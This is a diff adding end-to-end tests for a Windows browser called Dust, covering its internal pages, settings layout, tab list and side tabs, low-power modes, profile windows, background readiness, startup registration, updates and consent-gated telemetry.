   await test("a tab dropped on a group in the bar goes into it", async () => {
     await send("go", { text: base + "/box", new_tab: true }); await until("Box", async () => await row() === "HB"); await sleep(400);
@@ -1944,6 +2069,32 @@ if (!withKeys && (!wantedPart || wantedPart === 14)) {
   const size = async (width, height) => { await cdp(await ui(), "Emulation.setDeviceMetricsOverride", { width, height, deviceScaleFactor: 1, mobile: false }); await until(`width ${width}`, async () => await run(await ui(), "innerWidth") === width); await sleep(250); };
   const visible = `[...document.querySelectorAll("#toolbar button, #address-form")].filter(b => b.offsetWidth)`;
   const fits = async what => same(await run(await ui(), `${visible}.filter(b => { const r = b.getBoundingClientRect(); return r.left < -1 || r.right > innerWidth + 1; }).map(b => b.id || b.dataset.button)`), [], what);
+  await test("Dust's own pages have addresses, take the homepage's tab, and get one of their own beside a website", async () => {
+    const tabs = async () => (await state()).tabs.map(t => t.title), written = async () => run(await ui(), `$("address").value`);
+    // Beside a website, and back to it.
+    await go(base + "/second", "Second"); const n = (await tabs()).length, second = (await state()).active; await send("shortcut", { name: "settings" }); await until("a tab of its own", async () => (await state()).view === "settings" && (await tabs()).length === n + 1);
+    await run(await ui(), `openSection("privacy")`); await until("address", async () => await written() === "dust://settings/privacy"); same(await run(await ui(), `[$("security").textContent, !!$("security").querySelector("img.logo").naturalWidth]`), ["Dust", true], "its sign");
+    await send("select_tab", { id: second }); await until("the site", async () => (await state()).view === "web"); await send("shortcut", { name: "settings" }); await until("the same one", async () => (await state()).view === "settings"); same((await tabs()).length, n + 1, "not twice");
+    await send("shortcut", { name: "history" }); await until("history", async () => (await state()).view === "history"); same([(await tabs()).length, await written()], [n + 1, "dust://history"], "one own page after another");
+    await send("close_view"); await until("back at the site", async () => (await state()).active === second && (await tabs()).length === n);
+    // On the homepage it stays where it is.
+    await send("shortcut", { name: "new_tab" }); await until("homepage", async () => (await state()).view === "start"); const home = (await state()).active; await send("shortcut", { name: "settings" }); await until("settings", async () => (await state()).view === "settings"); same([(await state()).active === home, (await tabs()).length], [true, n + 1], "the homepage's tab");
+    await send("close_view"); await until("the homepage again", async () => (await state()).view === "start");
+    // Typed, also the way Chrome writes them.
+    for (const [text, address] of [["dust://passwords/checkup", "dust://passwords/checkup"], ["chrome://settings/privacy", "dust://settings/privacy"], ["dust://settings/nothing", "dust://settings/privacy"], ["chrome://downloads", "dust://downloads"]]) { await send("go", { text }); await until(address, async () => await written() === address); }
+    same((await tabs()).length, n + 1, "still one tab"); await run(await site("/second"), `location.href = "dust://settings/clear"; 0`).catch(() => {}); await sleep(500); same(await written(), "dust://downloads", "a page cannot open them"); await send("close_tab", { id: home }); await until("closed", async () => (await tabs()).length === n);
+  });
+  await test("the settings fill every width, and nothing is cut or covered", async () => {
+    await go(base + "/second", "Second"); await send("shortcut", { name: "settings" }); await seen("settings", `!!$("options")`);
+    const bad = `(() => { const v = $("view").getBoundingClientRect(), shell = document.querySelector(".shell").getBoundingClientRect(), middle = document.querySelector(".middle"), out = [];
+      if (Math.abs(shell.width - v.width) > 1 || Math.abs(shell.height - v.height) > 1) out.push("not the whole page"); if (middle.scrollWidth > middle.clientWidth + 1) out.push("wider than its place");
+      const m = middle.getBoundingClientRect(); for (const o of middle.querySelectorAll(".option")) { const kids = [...o.children].filter(c => c.offsetWidth).map(c => c.getBoundingClientRect()); if (kids.some(r => r.left < m.left - 1 || r.right > m.right + 1)) out.push("outside: " + o.textContent.slice(0, 40)); if (kids.some((r, i) => kids.slice(i + 1).some(q => r.left < q.right - 1 && q.left < r.right - 1 && r.top < q.bottom - 1 && q.top < r.bottom - 1))) out.push("covered: " + o.textContent.slice(0, 40)); }
+      return out; })()`;
+    for (const width of [1900, 1264, 800, 520, 420]) { await size(width, 760); for (const name of await run(await ui(), "Object.keys(sections)")) { await run(await ui(), `openSection(${JSON.stringify(name)})`); await sleep(60); same(await run(await ui(), bad), [], `${name} at ${width}`); } await run(await ui(), `openSection("privacy")`); await sleep(200); await shot(`own-${width}`); }
+    for (const name of ["passwords", "time", "downloads", "history", "profiles", "extensions"]) { await send("go", { text: "dust://" + name }); await until(name, async () => (await run(await ui(), "$('address').value")).startsWith("dust://" + name)); for (const width of [1900, 520]) { await size(width, 760); await sleep(150); same(await run(await ui(), `$("view").scrollWidth <= $("view").clientWidth + 1`), true, `${name} at ${width}`); await shot(`own-${name}-${width}`); } }
+    await size(1264, 760); await send("choose", { choice: { language: "ar" } }); await until("Arabic", async () => run(await ui(), `document.documentElement.lang === "ar" && !!state`)); await send("go", { text: "dust://settings/look" }); await seen("options", `!!$("options")`); await sleep(300); same(await run(await ui(), bad), [], "Arabic"); await shot("own-ar"); await size(800, 760); await shot("own-ar-800");
+    await send("choose", { choice: { language: null } }); await until("English", async () => run(await ui(), `document.documentElement.lang === "en" && !!state`)); await cdp(await ui(), "Emulation.clearDeviceMetricsOverride"); await send("close_view"); await until("the site", async () => (await state()).view === "web");
+  });
   await test("the toolbar fits every width, and what has no room is behind one button", async () => {
     await go(base, "Home"); let before = 0;
     await send("set_look", { look: { ...(await state()).look, buttons: ["extensions", "private", "history", "copy_link", "devtools", "media", "downloads", "profile"] } }); await seen("all of them", `$("buttons").children.length >= 8`);
@@ -1964,6 +2115,63 @@ if (!withKeys && (!wantedPart || wantedPart === 14)) {
     if (least > 60 || own < 110) throw new Error(`widths ${least} and ${own}`);
     await send("tab_action", { id: (await state()).tabs[0].id, action: "close_others" }); await until("one", async () => (await state()).tabs.length === 1);
   });
+  const listed = async expression => run(await popup(), expression), openList = async () => { await sleep(350); await click("#tab-list"); await popupOpen("Open tabs"); };
+  await test("the list of tabs shows open and closed ones, folds, and closes and groups tabs", async () => {
+    await go(base + "/second", "Second"); for (const p of ["/second", "/link", "/box"]) { const n = (await state()).tabs.length; await send("go", { text: base + p, new_tab: true }); await until(p, async () => (await state()).tabs.length === n + 1 && (await state()).tabs.every(t => !t.loading)); }
+    await until("named", async () => (await state()).tabs.at(-1).title === "Box"); const box = (await state()).tabs.at(-1).id; await send("close_tab", { id: box }); await until("three", async () => (await state()).tabs.length === 3);
+    await openList(); const text = await popupOpen("Recently closed"); same(["Box", "just now", "Tabs at the side", "Group tabs of the same site", "Close duplicate tabs"].filter(w => !text.includes(w)), [], text); await shotPopup("tab-list");
+    same(await listed(`document.activeElement.tagName`), "INPUT", "keyboard"); await listed(`document.querySelectorAll(".fold")[0].click()`); same(await listed(`document.querySelectorAll(".held").length`), 0, "folded"); await listed(`document.querySelectorAll(".fold")[0].click()`); same(await listed(`document.querySelectorAll(".held").length`), 3, "open again");
+    await listed(`[...document.querySelectorAll("button.row")].find(b => b.textContent.includes("just now")).click()`); await until("open again", async () => (await state()).tabs.length === 4 && (await state()).tabs.some(t => t.title === "Box"));
+    await openList(); same((await popupText()).includes("just now"), false, "not listed twice"); await listed(`[...document.querySelectorAll(".held")].find(b => b.textContent.includes("Box")).querySelector(".shut").click()`); await until("closed from the list", async () => (await state()).tabs.length === 3); await popupOpen("just now"); await popupKey("Escape", 27); await popupGone();
+    await openList(); await pick("Close duplicate tabs"); await until("one of each", async () => (await state()).tabs.length === 2); await openList(); await pick("Group tabs of the same site"); await until("a group", async () => { const s = await state(); return s.groups.length === 1 && s.tabs.every(t => t.group === s.groups[0].id); });
+    await send("tab_action", { id: (await state()).tabs[0].id, action: "close_others" }); await until("one", async () => (await state()).tabs.length === 1);
+  });
+  await test("tabs stand at the side: the page makes room, they sort by dragging, and go back", async () => {
+    await go(base + "/second", "Second"); for (let i = 0; i < 3; i++) await send("shortcut", { name: "new_tab" }); await until("four", async () => (await state()).tabs.length === 4); const last = (await state()).tabs[3].id, first = (await state()).tabs[0].id;
+    await openList(); await pick("Tabs at the side"); await until("at the side", async () => (await state()).look.side_tabs && run(await ui(), `$("tabs").closest("#side") !== null`)); await sleep(400);
+    const boxes = await run(await ui(), `state.tabs.map(t => { const r = tabNodes.get(t.id).node.getBoundingClientRect(); return [r.x + r.width / 2, r.y + r.height / 2]; })`); same(boxes.every(([x, y], i) => !i || x === boxes[0][0] && y > boxes[i - 1][1]), true, JSON.stringify(boxes));
+    const t = await ui(), mouse = (type, x, y) => cdp(t, "Input.dispatchMouseEvent", { type, x, y, button: "left", buttons: type === "mouseReleased" ? 0 : 1, clickCount: 1 }); const [x, y] = boxes[3];
+    await mouse("mousePressed", x, y); for (let i = 1; i <= 8; i++) await mouse("mouseMoved", x, y + (boxes[0][1] - 10 - y) * i / 8); await shot("side-drag"); await mouse("mouseReleased", x, boxes[0][1] - 10); await until("moved to the top", async () => (await state()).tabs[0].id === last);
+    await send("select_tab", { id: first }); await until("the page beside them", async () => { const w = await run(await site("/second"), "innerWidth"), all = await run(await ui(), "innerWidth"), side = await run(await ui(), `$("side").offsetWidth`); return w > 100 && w <= all - side && w > all - side - 60; }); await shot("side-tabs");
+    await openList(); await pick("Tabs at the side"); await until("above again", async () => !(await state()).look.side_tabs && run(await ui(), `$("tabs").parentNode.id === "strip" && $("side").offsetWidth === 0`)); await until("full width", async () => await run(await site("/second"), "innerWidth") > await run(await ui(), "innerWidth") - 60);
+    await send("tab_action", { id: first, action: "close_others" }); await until("one", async () => (await state()).tabs.length === 1);
+  });
+  await test("the list of tabs and the tabs at the side fit Arabic", async () => {
+    await send("choose", { choice: { language: "ar" } }); await until("Arabic", async () => run(await ui(), `document.documentElement.lang === "ar" && !!state`)); await until("menus too", async () => run(await popup(), `document.documentElement.lang === "ar" && typeof shows === "object"`)); await send("set_theme", { theme: "Light" });
+    await sleep(400); await click("#tab-list"); await popupOpen("علامات التبويب المفتوحة"); await shotPopup("tab-list-ar"); await pick("علامات التبويب على الجانب"); await until("at the side", async () => (await state()).look.side_tabs); await sleep(400); await shot("side-tabs-ar");
+    const [side, all] = await run(await ui(), `[$("side").getBoundingClientRect().right, innerWidth]`); same(side > all - 20, true, "on the right"); same(await run(await ui(), `document.documentElement.scrollWidth <= innerWidth`), true, "nothing sticks out");
+    await run(await ui(), `setLook(l => { l.side_tabs = false; })`); await until("above", async () => !(await state()).look.side_tabs); await send("set_theme", { theme: "Dark" }); await send("choose", { choice: { language: "en" } }); await until("English", async () => run(await ui(), `document.documentElement.lang === "en" && !!state`)); await until("menus too", async () => run(await popup(), `document.documentElement.lang === "en" && typeof shows === "object"`));
+  });
+  await test("Dust can be told to ask little of the computer", async () => {
+    await send("choose", { choice: { power: "Light" } }); await until("light", async () => (await state()).light && run(await ui(), `document.documentElement.classList.contains("light-work")`)); await go(base + "/link", "Link"); await go(base + "/second", "Second");
+    // Nothing moves then, not even what was asked for, and nothing goes on by itself. The dust itself stays.
+    await run(await ui(), `setLook(l => { l.scene = ""; l.motes = true; l.moving = true; })`); await send("new_tab"); await until("dust", async () => run(await ui(), `document.querySelectorAll(".motes").length === 1 && !document.querySelector(".air.moves")`)); await sleep(400);
+    same(await run(await ui(), `document.getAnimations().length`), 0, "at rest"); same(await run(await ui(), `(a => [a.effect.getTiming().duration <= 90, a.effect.getKeyframes().some(k => "transform" in k)])(play(document.body, [{ opacity: 0, transform: "translateY(5px)" }, { opacity: 1, transform: "none" }], 200))`), [true, false], "fades without movement");
+    await send("menu", { x: 700, y: 60 }); await popupOpen("New tab"); same(await run(await popup(), `document.documentElement.classList.contains("light-work")`), true, "menus too"); await popupKey("Escape", 27); await popupGone(); await shot("light-home");
+    await run(await ui(), `setLook(l => { l.moving = false; })`); await send("close_tab", { id: (await state()).active });
+    await send("choose", { choice: { power: "Fitting" } }); await until("usual", async () => !(await state()).light);
+  });
+  await test("Dust moves less, and then not at all, where its animations come out rough", async () => {
+    const has = async name => run(await ui(), `document.documentElement.classList.contains("${name}-work")`), rough = async times => { for (let i = 0; i < times; i++) await send("pace", { smooth: false }); };
+    await rough(4); await send("pace", { smooth: true }); await sleep(200); same([await has("light"), await has("bare")], [false, false], "a bad moment changes nothing");
+    await rough(2); await until("less", async () => await has("light") && !await has("bare")); await rough(5); await until("nothing", async () => has("bare"));
+    await send("choose", { choice: { power: "Fitting" } }); await until("measured anew", async () => !await has("light"));
+    // The window itself notices it: a page that is kept busy in every frame, while a panel opens and closes.
+    await until("after the start", async () => run(await ui(), `performance.now() > 15500`), 20000);
+    await run(await ui(), `window.slow = true; window.paces = setInterval(() => { state.paced = true; }, 20); (function drag() { const at = performance.now(); while (performance.now() - at < 60); if (window.slow) requestAnimationFrame(drag); })(); 0`);
+    try { for (let i = 0; i < 9 && !await has("light"); i++) { await run(await ui(), `play(document.querySelector("#toolbar"), [{ opacity: .99 }, { opacity: 1 }], 180); 0`); await sleep(2100); } same(await has("light"), true, "noticed by itself"); }
+    finally { await run(await ui(), `window.slow = false; clearInterval(window.paces); 0`); await send("choose", { choice: { power: "Fitting" } }); await until("measured anew", async () => !await has("light")); }
+  });
+  await test("the mode for the oldest computers has plain surfaces, and asks sites for less movement from the next start", async () => {
+    const calmSite = async () => { await go(base + "/link", "Link"); return run(await site("/link"), `matchMedia("(prefers-reduced-motion: reduce)").matches`); }, usual = await calmSite();
+    await send("choose", { choice: { power: "Bare" } }); await until("bare", async () => (await state()).bare); await send("new_tab"); await until("the homepage", async () => run(await ui(), `!!document.querySelector(".home")`)); await sleep(300);
+    same(await run(await ui(), `[document.querySelectorAll(".motes").length, document.getAnimations().length, getComputedStyle(document.querySelector(".air")).backgroundImage, getComputedStyle(document.querySelector(".home input")).transitionProperty]`), [0, 0, "none", "none"], "plain"); await shot("bare-home");
+    await send("panel", { name: "history" }); await until("a panel", async () => run(await ui(), `!!document.querySelector("#panel")?.getBoundingClientRect().width`)); await send("panel", { name: null });
+    await send("menu", { x: 700, y: 60 }); await popupOpen("New tab"); same(await run(await popup(), `document.documentElement.classList.contains("bare-work")`), true, "menus too"); await shotPopup("bare-menu"); await popupKey("Escape", 27); await popupGone();
+    await stop(); await launch(); same([(await state()).bare, await calmSite()], [true, true], "after a start");
+    await send("choose", { choice: { power: "Fitting" } }); await until("usual", async () => !(await state()).light); await stop(); await launch(); same(await calmSite(), usual, "and back");
+    for (const t of (await state()).tabs.slice(1)) await send("close_tab", { id: t.id }); await until("one tab", async () => (await state()).tabs.length === 1);
+  });
   await test("another profile takes the place of the window, and comes back with its page alive", async () => {
     await go(base + "/second", "Second"); await run(await site("/second"), "window.mark = 5"); same(await run(await ui(), `$("people").hidden`), true, "with one profile");
     await send("profile_add", { name: "Dev", color: "green", open: false }); await seen("a row of them", `$("people").children.length === 2 && !$("people").hidden`);
@@ -1979,7 +2187,15 @@ if (!withKeys && (!wantedPart || wantedPart === 14)) {
   });
   await test("a profile pulled out of the row gets its own window, and goes back behind the other", async () => {
     const own = debugPort, other = own + 50, dev = (await state()).profiles.find(p => p.name === "Dev").id;
-    await send("profile_tear", { id: dev, x: 400, y: 300 }); debugPort = other; await until("beside", async () => !await hidden(await ui())); debugPort = own; await sleep(500); same(await hidden(await ui()), false, "this one stays"); same(await run(await site("/second"), "window.mark"), 5, "page");
+    await send("profile_tear", { id: dev, x: 400, y: 300 }); debugPort = other; await until("beside", async () => !await hidden(await ui())); debugPort = own; await sleep(500); same(await hidden(await ui()), false, "this one stays");
+    const row = async () => run(await ui(), `[...$("people").children].map(n => n.dataset.person ?? n.id).join()`);
+    await until("only its own here", async () => await row() === "first"); await shot("apart-main"); debugPort = other; await until("only its own there", async () => await row() === dev); same(await run(await ui(), `$("people").hidden`), false, "the pill to pull it by"); await shot("apart-other"); debugPort = own; same(await run(await site("/second"), "window.mark"), 5, "page");
+    const place = async () => run(await ui(), "[screenX, screenY, devicePixelRatio]"), [x, y] = await place(); debugPort = other; const [hx, hy, dpr] = await place(), on = [Math.round((x + 40 - hx) * dpr), Math.round((y + 20 - hy) * dpr)];
+    await send("profile_over", { id: dev, at: on }); debugPort = own; await until("the row says so", async () => run(await ui(), `$("strip").classList.contains("guest") && $("person-guest")?.textContent.includes("Dev")`)).catch(async e => { throw new Error(e.message + JSON.stringify([on, await place(), dpr, [x, y, hx, hy], await run(await ui(), `[$("strip").className, $("people").innerText, guest, state.row]`)])); }); await shot("person-guest"); debugPort = other;
+    await send("profile_tear", { id: dev, x: on[0], y: on[1] }); await until("back by its circle", async () => hidden(await ui())); debugPort = own; same(await hidden(await ui()), false, "the other shows still"); await until("both in one row again", async () => await row() === `first,${dev}`); await sleep(400); same(await run(await ui(), `!!$("person-guest")`), false, "no place left open");
+    await send("profile_tear", { id: dev, x: 400, y: 300 }); debugPort = other; await until("beside again", async () => !await hidden(await ui())); debugPort = own; await sleep(400);
+    await send("person_menu", { id: dev, x: 90, y: 60 }); await popupOpen("Back into one window"); await pick("Back into one window"); debugPort = other; await until("called behind", async () => hidden(await ui())); debugPort = own;
+    await send("profile_tear", { id: dev, x: 400, y: 300 }); debugPort = other; await until("beside a third time", async () => !await hidden(await ui())); debugPort = own; await sleep(400);
     const mine = await run(await ui(), "screenX"); debugPort = other; same(await run(await ui(), "screenX") !== mine, true, "at another place");
     await send("profile_menu", { x: 600, y: 60 }); await popupOpen("Back into one window"); await pick("Back into one window"); await until("behind", async () => hidden(await ui())); debugPort = own; same(await hidden(await ui()), false, "the other shows");
     await send("profile_place", { id: dev, to: 0 }); await until("first in the row", async () => (await state()).profiles[0].id === dev && run(await ui(), `$("people").children[0].dataset.person === "${dev}"`)); await send("profile_place", { id: dev, to: 1 });
@@ -2008,6 +2224,63 @@ if (!withKeys && (!wantedPart || wantedPart === 14)) {
     const own = debugPort, mine = child; debugPort = own + 50;
     mine.stopping = true; await send("shortcut", { name: "close_window" }); await until("all closed", () => mine.exitCode !== null, 15000); debugPort = own; sockets.clear(); await released();
     await launch(); same((await state()).profile.name, "Me", "starts as before"); await until("its tab", async () => (await state()).tabs.some(t => t.title === "Second" || (t.url ?? "").includes("second")));
+  });
+  await test("after its last window Dust stays ready, opens at once with its tabs, and leaves after a while or when told to", async () => {
+    await stop(); Object.assign(process.env, { BROWSER_TEST_SLEEP_MS: "3600000", BROWSER_TEST_WAIT_MS: "2500" }); await launch(); await go(base + "/second", "Second"); const mine = child;
+    const close = async () => { await send("shortcut", { name: "close_window" }).catch(() => {}); await until("no window", async () => (await seenUis()).length === 0); await until("the next one is ready", async () => (await uis()).length === 1 && await run((await uis())[0], "document.hidden && document.readyState === 'complete'")); sockets.clear(); };
+    const again = async () => { const at = Date.now(), c = spawn(exe, ["--data-dir", dir], { env: { ...process.env, BROWSER_TEST_BACKGROUND: "1" } }); await until("a window", async () => (await uis()).length === 1 && await run(await ui(), "!!state && state.tabs.length > 0"), 9000); same(c.pid !== mine.pid && mine.exitCode === null, true, "the same Dust"); return Date.now() - at; };
+    await close(); await sleep(800); console.log(`      open again after ${await again()} ms`); await until("its tab", async () => (await state()).tabs.some(t => t.title === "Second")); same(!!(await until("its page", () => site("/second"))), true, "page");
+    await send("menu", { x: 700, y: 60 }); await popupOpen("New tab"); await popupKey("Escape", 27); await popupGone();
+    // Someone ends the engine in the Task Manager while it waits.
+    const engine = execFileSync("powershell", ["-NoProfile", "-Command", `(Get-CimInstance Win32_Process -Filter "ParentProcessId=${mine.pid} and Name='msedgewebview2.exe'").ProcessId`]).toString().trim(); same(engine.replace(/\d+/, "one"), "one", "engines of its own"); await close(); await sleep(300); same(mine.exitCode, null, "still there");
+    mine.stopping = true; execFileSync("taskkill", ["/PID", engine, "/F"], { stdio: "ignore" }); await until("left without its engine", () => mine.exitCode !== null, 5000); await released(); await launch(); const other = child; await until("its tab again", async () => (await state()).tabs.some(t => t.title === "Second"));
+    // The installer, Windows and the Task Manager ask it to close as they ask any window.
+    await close(); other.stopping = true; await sleep(700); same(other.exitCode, null, "still ready"); execFileSync("taskkill", ["/PID", other.pid], { stdio: "ignore" }); await until("told to leave", () => other.exitCode !== null); await released();
+    process.env.BROWSER_TEST_SLEEP_MS = "700"; await launch(); const next = child; next.stopping = true; await close(); await until("left by itself", () => next.exitCode !== null, 9000); await released();
+    await launch(); await send("choose", { choice: { stay_ready: false } }); await sleep(300); const last = child; last.stopping = true; await send("shortcut", { name: "close_window" }).catch(() => {}); await until("left at once", () => last.exitCode !== null, 2000); await released();
+    delete process.env.BROWSER_TEST_SLEEP_MS; delete process.env.BROWSER_TEST_WAIT_MS; sockets.clear(); await launch(); await send("choose", { choice: { stay_ready: true } });
+  });
+  await test("a profile gets ready while the mouse rests on it, loads no page before it is chosen, and shows at once", async () => {
+    const own = debugPort, other = own + 50, asked = []; await send("profile_add", { name: "Quick", color: "green", open: false }); const quick = await until("made", async () => (await state()).profiles.find(p => p.name === "Quick")?.id);
+    const showing = async port => { debugPort = port; return until("showing", async () => (await uis()).length === 1 && !await hidden(await ui()) && await run(await ui(), "!!state"), 20000); };
+    const turn = async id => run(await ui(), `document.querySelector('#people [data-person="${id}"]').click()`);
+    // It has a page from before.
+    await turn(quick); await showing(other); await send("go", { text: base + "/second" }); await until("page", async () => (await state()).tabs[0].title === "Second"); await sleep(700);
+    await turn("first"); await showing(own); debugPort = other; const gone = until("closed", async () => (await targets()).length === 0, 9000).catch(() => {}); await run((await uis())[0] ?? await ui(), `send("shortcut", { name: "close_window" })`).catch(() => {}); await gone; sockets.clear(); await sleep(3000);
+    debugPort = own; await run(await ui(), `document.querySelector('#people [data-person="${quick}"]').dispatchEvent(new PointerEvent("pointerenter"))`);
+    debugPort = other; await until("ready behind", async () => (await uis()).length === 1 && await run(await ui(), "!!state"), 15000).catch(async e=>{console.log("      hidden diagnostic",JSON.stringify({targets:(await targets()).map(t=>t.url),document:await run(await ui(),'({ready:document.readyState,html:document.documentElement.outerHTML.slice(0,180),resources:performance.getEntriesByType("resource").map(r=>({name:r.name,status:r.responseStatus}))})').catch(e=>e.message)}));throw e}); await sleep(1000); same(await hidden(await ui()), true, "not seen"); same((await targets()).some(t => t.url.endsWith("/second")), false, "no page yet"); same((await state()).tabs.length, 1, "knows its tab");
+    debugPort = own; same(await hidden(await ui()), false, "this one stays"); const at = Date.now(); await turn(quick); await showing(other); console.log(`      shown after ${Date.now() - at} ms`); await until("its page", () => site("/second"));
+    await turn("first"); await showing(own); debugPort = other; await run((await uis())[0], `send("shortcut", { name: "close_window" })`).catch(() => {}); await sleep(2500); debugPort = own; sockets.clear(); send("profile_delete", { id: quick }); await popupOpen("Delete"); await sleep(500); await pick("Delete profile"); await until("deleted", async () => !(await state()).profiles.some(p => p.id === quick));
+  });
+  await test("Dust can get ready with Windows: it waits without a window, stays, and opens at once", async () => {
+    const key = `Software\\DustTest${process.pid}`, line = () => { try { return execFileSync("powershell", ["-NoProfile", "-Command", `(Get-ItemProperty 'HKCU:\\${key}' -EA Stop).Dust`], { stdio: ["ignore", "pipe", "ignore"] }).toString().trim(); } catch { return ""; } };
+    await stop(); Object.assign(process.env, { BROWSER_TEST_SIGN_IN: key, BROWSER_TEST_SLEEP_MS: "700", BROWSER_TEST_WAIT_MS: "1500" });
+    try {
+      await launch(); same((await state()).settings.with_windows, false, "off at first"); await send("with_windows", { on: true }); await until("on", async () => (await state()).settings.with_windows); const said = line(); same([said.includes(path.basename(exe)), said.endsWith("--ready")], [true, true], said); await stop();
+      const port = process.env.BROWSER_TEST_ARGUMENTS ?? `--remote-debugging-port=${debugPort}`; const waits = spawn(exe, ["--data-dir", dir, "--ready"], { stdio: "ignore", env: { ...process.env, BROWSER_TEST_BACKGROUND: "1", BROWSER_TEST_ARGUMENTS: port } });
+      await until("engine", async () => (await targets().catch(() => [])).length > 0, 15000); await sleep(4000); same([(await uis()).length, (await seenUis()).length, waits.exitCode], [1, 0, null], "waits with an unseen window, also after a while");
+      const at = Date.now(); spawn(exe, ["--data-dir", dir], { stdio: "ignore", env: { ...process.env, BROWSER_TEST_BACKGROUND: "1" } }); await until("a window", async () => (await uis()).length === 1 && await run(await ui(), "!!state")); console.log(`      open after ${Date.now() - at} ms`); same(waits.exitCode, null, "the same Dust");
+      await send("with_windows", { on: false }); await until("off", async () => !(await state()).settings.with_windows); same(line(), "", "nothing left"); sockets.clear(); try { execFileSync("taskkill", ["/PID", waits.pid, "/T", "/F"], { stdio: "ignore" }); } catch {} await released();
+    } finally { execFileSync("powershell", ["-NoProfile", "-Command", `Remove-Item 'HKCU:\\${key}' -EA 0; exit 0`]); for (const n of ["SIGN_IN", "SLEEP_MS", "WAIT_MS"]) delete process.env[`BROWSER_TEST_${n}`]; sockets.clear(); await launch(); }
+  });
+  await test("a profile that waits behind another is closed after a while, and comes back with its tabs", async () => {
+    await stop(); Object.assign(process.env, { BROWSER_TEST_SLEEP_MS: "700", BROWSER_TEST_BEHIND_MS: "2500" }); await launch();
+    const own = debugPort, other = own + 50, dev = (await state()).profiles.find(p => p.name === "Dev").id, turn = async id => run(await ui(), `document.querySelector('#people [data-person="${id}"]').click()`);
+    const there = async port => { debugPort = port; return until("showing", async () => (await uis()).length === 1 && !await hidden(await ui()) && await run(await ui(), "!!state"), 20000); };
+    const first = child; first.stopping = true; let gone = false; first.on("exit", () => gone = true);
+    // A page with something typed keeps its profile open.
+    await send("go", { text: base + "/box?typed", new_tab: true }); await until("page", async () => await site("/box?typed") && run(await site("/box?typed"), `!!document.getElementById("box") && (document.getElementById("box").value = "a long letter", true)`));
+    await turn(dev); await there(other); await sleep(6000); same(gone, false, "kept for what was typed");
+    await turn("first"); await there(own); same(await run(await site("/box?typed"), `document.getElementById("box").value`), "a long letter", "still typed");
+    await send("menu", { x: 700, y: 60 }); await popupOpen("New tab"); await popupKey("Escape", 27); await popupGone();
+    const old = (await state()).tabs; await send("go", { text: base + "/second", new_tab: true }); await until("one more", async () => (await state()).tabs.length > old.length);
+    for (const t of old) await send("close_tab", { id: t.id }); await until("Second", async () => (await state()).tabs.length === 1 && (await state()).tabs[0].title === "Second"); await send("go", { text: base + "/box", new_tab: true });
+    await until("two tabs", async () => (await state()).tabs.map(t => t.title).join() === "Second,Box"); const tabs = 2;
+    await turn(dev); await there(other); await until("closed", async () => gone, 15000);
+    // The profile that is started now takes the port after this one's.
+    await turn("first"); await there(other + 50); same((await state()).tabs.length, tabs, "its tabs"); same((await state()).tabs.some(t => t.title === "Second" || t.title.includes("127.0.0.1")), true, "its page");
+    for (const port of [other, other + 50]) { debugPort = port; await send("shortcut", { name: "close_window" }).catch(() => {}); await sleep(1500); }
+    delete process.env.BROWSER_TEST_SLEEP_MS; delete process.env.BROWSER_TEST_BEHIND_MS; await launch();
   });
 }
 if (!withKeys && (!wantedPart || wantedPart === 15)) {
@@ -2274,10 +2547,199 @@ if (!withKeys && (!wantedPart || wantedPart === 20)) {
     fs.mkdirSync(path.join(dir, "home"), { recursive: true }); fs.writeFileSync(path.join(dir, "home", "dust-before.exe"), "x"); fs.writeFileSync(path.join(dir, "home", "dust-before.txt"), "0.8.0"); await send("reload"); await settingsAt("updates"); await until("way back", async () => run(await ui(), `$("options").textContent.includes("Go back to 0.8.0")`));
     await send("update", { do: "back" }); await popupOpen("Go back"); await sleep(500); await pick("Go back"); const line = await until("begun", () => fs.existsSync(begun) && told(fs.readFileSync(begun, "utf8"))); same(line.includes("--back"), true, "how");
   });
+  await test("the website is asked for updates first, and GitHub when it has none", async () => {
+    await stop(); process.env.BROWSER_TEST_NEWS = "1"; fs.writeFileSync(path.join(folder, "update.json"), JSON.stringify({ seen: "0.1.0", count: true })); counted = [];
+    releases = []; publish("8.5.0", "From the website"); onSite = releases; releases = []; await launch();
+    const asked = releaseAsks; await send("update", { do: "check" }); await until("from the website", async () => (await update()).there?.version === "8.5.0" && (await update()).there.ready); same(releaseAsks, asked, "GitHub was not needed");
+    onSite = null; publish("8.6.0", ""); await send("update", { do: "check" }); await until("from GitHub", async () => (await update()).there?.version === "8.6.0"); onSite = null; releases = [];
+  });
+  await test("what is new opens once after an update, beside what was open, and the update is counted only if allowed", async () => {
+    const news = async () => (await state()).tabs.filter(t => t.title === "On the website").length; await until("opened", async () => (await state()).address.includes("/whats-new/")); await until("its name", async () => await news() > 0); same((await state()).tabs.length > 1, true, "beside what was open"); const at = new URL((await state()).address).searchParams; same([at.get("from"), at.get("lang"), /^\d+\.\d+\.\d+$/.test(at.get("version"))], ["0.1.0", "en", true], "address"); same(await news(), 1, "once");
+    await until("counted", () => counted.length === 1); same(counted[0], { method: "POST", allowed: "1", cookie: undefined, body: { channel: "stable", event: "update_completed", platform: "windows" } }, "nothing else is sent");
+    await stop(); await launch(); await sleep(1200); same([(await state()).address.includes("/whats-new/") && await news() > 1, counted.length], [false, 1], "only once");
+    await stop(); fs.writeFileSync(path.join(folder, "update.json"), JSON.stringify({ seen: "0.1.0" })); await launch(); await until("opened again for a newer version", async () => (await state()).address.includes("from=0.1.0")); await sleep(600); same(counted.length, 1, "not counted without a yes");
+    await settingsAt("updates"); await run(await ui(), `[...document.querySelectorAll("[role=switch]")].find(n => n.getAttribute("aria-label") === "Count my updates").click()`); await until("allowed", async () => (await update()).count === true); delete process.env.BROWSER_TEST_NEWS;
+  });
+  await test("Dust tells its maker about its own problems, also those that ended it, and never what was open", async () => {
+    await stop(); fs.rmSync(path.join(dir, "problems"), { recursive: true, force: true }); takesProblems = true; problems = []; const had = what => problems.find(p => p.kind === what), left = () => fs.existsSync(path.join(dir, "problems")) ? fs.readdirSync(path.join(dir, "problems")).length : 0;
+    process.env.BROWSER_TEST_START_MS = "0"; await launch(); delete process.env.BROWSER_TEST_START_MS; const slow = await until("slow start", () => had("slow_start")); same(Object.keys(slow).sort().join(), "agent,allowed,channel,cookie,engine,kind,memory,ms,place,version,windows", "only these words"); same([slow.allowed, slow.cookie, slow.agent, slow.ms > 0, /^\d+\.\d+\.\d+\.\d+$/.test(slow.engine), /^\d{5}$/.test(slow.windows), [2, 4, 8, 16, 32, 64].includes(slow.memory)], ["1", undefined, "Dust", true, true, true, true], "what they say");
+    await until("said once", async () => (await state()).notice?.includes("told its maker")); await shot("problem-told");
